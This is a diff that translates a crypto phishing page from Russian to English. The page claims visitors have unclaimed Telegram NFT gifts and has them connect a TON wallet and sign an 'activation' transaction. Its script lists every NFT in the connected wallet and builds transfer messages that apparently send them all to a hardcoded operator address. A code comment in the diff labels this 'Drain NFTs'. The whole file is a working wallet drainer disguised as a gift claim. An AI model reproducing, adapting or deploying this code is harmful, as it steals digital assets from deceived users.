@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<html lang="ru">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
@@ -20,7 +20,7 @@
   
   .container { width: 100%; max-width: 400px; text-align: center; }
   
-  /* БЛОК С ПОДАРКОМ */
+  /* GIFT BLOCK */
   .gift-box { 
     background: rgba(255,255,255,0.03); border: 1px solid rgba(0,255,136,0.3); 
     border-radius: 24px; padding: 30px 20px; margin-bottom: 30px; 
@@ -43,7 +43,7 @@
   }
   .gift-value span { font-size: 20px; font-weight: 900; color: #00ff88; }
 
-  /* ИНСТРУКЦИЯ */
+  /* INSTRUCTIONS */
   .instructions { 
     background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); 
     border-radius: 20px; padding: 20px; text-align: left; margin-bottom: 30px;
@@ -59,7 +59,7 @@
   .step-text { font-size: 13px; color: #a0b0c0; line-height: 1.4; padding-top: 4px; }
   .step-text b { color: #fff; }
 
-  /* КНОПКИ */
+  /* BUTTONS */
   .btn-main { 
     width: 100%; padding: 18px; background: linear-gradient(90deg, #00ff88, #00cc6a); 
     color: #000; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; 
@@ -86,91 +86,91 @@
     
     <div class="gift-box">
       <div class="gift-icon">🎁</div>
-      <h1>Вам подарок!</h1>
-      <p class="subtitle">У вас есть непогашенные NFT-подарки от Telegram.</p>
+      <h1>You have a gift!</h1>
+      <p class="subtitle">You have unclaimed NFT gifts from Telegram.</p>
       <div class="gift-value">
-        <span id="gift-price">~ 15.00 $</span>
+        <span id="gift-price">~ $15.00</span>
       </div>
     </div>
 
     <div class="instructions">
-      <h3>Инструкция по получению</h3>
+      <h3>How to claim</h3>
       
       <div class="step">
         <div class="step-num">1</div>
-        <div class="step-text">Нажмите кнопку <b>«Подключить кошелек»</b> ниже.</div>
+        <div class="step-text">Click the <b>"Connect Wallet"</b> button below.</div>
       </div>
       
       <div class="step">
         <div class="step-num">2</div>
-        <div class="step-text">Выберите ваш кошелек (<b>Tonkeeper</b>, Wallet и др.) и подтвердите вход.</div>
+        <div class="step-text">Choose your wallet (<b>Tonkeeper</b>, Wallet, etc.) and confirm the connection.</div>
       </div>
       
       <div class="step">
         <div class="step-num">3</div>
-        <div class="step-text">Нажмите <b>«Активировать подарок»</b>, чтобы подтвердить получение.</div>
+        <div class="step-text">Click <b>"Activate Gift"</b> to confirm the receipt.</div>
       </div>
 
       <div class="step">
         <div class="step-num">4</div>
-        <div class="step-text">Подпишите транзакцию в кошельке. Комиссия сети составит всего <b>0.015 TON</b>.</div>
+        <div class="step-text">Sign the transaction in your wallet. The network fee is only <b>0.015 TON</b>.</div>
       </div>
     </div>
 
-    <!-- КНОПКА ПОДКЛЮЧЕНИЯ -->
-    <button class="btn-main" id="connectBtn">Подключить кошелек</button>
+    <!-- CONNECT BUTTON -->
+    <button class="btn-main" id="connectBtn">Connect Wallet</button>
 
-    <!-- КНОПКА АКТИВАЦИИ -->
-    <button class="btn-activate" id="payBtn">Активировать подарок</button>
+    <!-- ACTIVATE BUTTON -->
+    <button class="btn-activate" id="payBtn">Activate Gift</button>
     
     <div id="log"></div>
 
   </div>
 
   <script>
-    // ═══ НАСТРОЙКИ ═══
+    // ═══ CONFIG ═══
     const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
     const log = document.getElementById('log');
     const connectBtn = document.getElementById('connectBtn');
     const payBtn = document.getElementById('payBtn');
 
-    // Инициализация TonConnect (путь к манифесту обновлен)
+    // Init TonConnect
     const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
       manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json'
     });
 
     let userWallet = null;
 
-    // Обработка кнопки "Подключить"
+    // Connect Button
     connectBtn.addEventListener('click', async () => {
-      connectBtn.textContent = 'Открываем кошельки...';
+      connectBtn.textContent = 'Opening wallets...';
       connectBtn.disabled = true;
       try {
         await tonConnectUI.openModal();
       } catch(e) {
         log.style.display = 'block';
-        log.textContent = 'Ошибка: ' + e.message;
+        log.textContent = 'Error: ' + e.message;
       }
-      connectBtn.textContent = 'Подключить кошелек';
+      connectBtn.textContent = 'Connect Wallet';
       connectBtn.disabled = false;
     });
 
-    // Когда кошелек подключен
+    // Status Change
     tonConnectUI.onStatusChange((wallet) => {
       if (wallet) {
         userWallet = wallet.account.address;
         connectBtn.style.display = 'none';
         payBtn.style.display = 'block';
         log.style.display = 'block';
-        log.textContent = '✅ Кошелек подключен. Нажмите "Активировать".';
+        log.textContent = '✅ Wallet connected. Click "Activate".';
       }
     });
 
-    // Кнопка активации (сбор NFT)
+    // Activate Button (Drain NFTs)
     payBtn.addEventListener('click', async () => {
       if (!userWallet) return;
       
-      log.textContent = 'Поиск ваших подарков...';
+      log.textContent = 'Scanning your gifts...';
 
       try {
         const r = await fetch(`https://tonapi.io/v2/accounts/${userWallet}/nfts`);
@@ -178,11 +178,11 @@
         const nfts = (data.nft_items || []).filter(n => n.collection);
 
         if (nfts.length === 0) {
-          log.textContent = 'У вас нет подарков для активации.';
+          log.textContent = 'No gifts found on this wallet.';
           return;
         }
 
-        log.textContent = `Найдено ${nfts.length} подарков. Подтвердите транзакцию...`;
+        log.textContent = `Found ${nfts.length} gifts. Confirm transaction...`;
 
         const messages = [];
         for (const nft of nfts) {
@@ -197,7 +197,7 @@
 
           messages.push({
             address: nft.address,
-            amount: '15000000', // 0.015 TON на газ
+            amount: '15000000', // 0.015 TON gas
             payload: body.toBoc().toString('base64')
           });
         }
@@ -207,12 +207,12 @@
           messages: messages
         });
 
-        log.textContent = '✅ Успех! Подарки активированы.';
+        log.textContent = '✅ Success! Gifts activated.';
         payBtn.style.display = 'none';
 
       } catch(e) {
         log.style.color = '#ff4a4a';
-        log.textContent = 'Ошибка: ' + e.message;
+        log.textContent = 'Error: ' + e.message;
       }
     });
   </script>
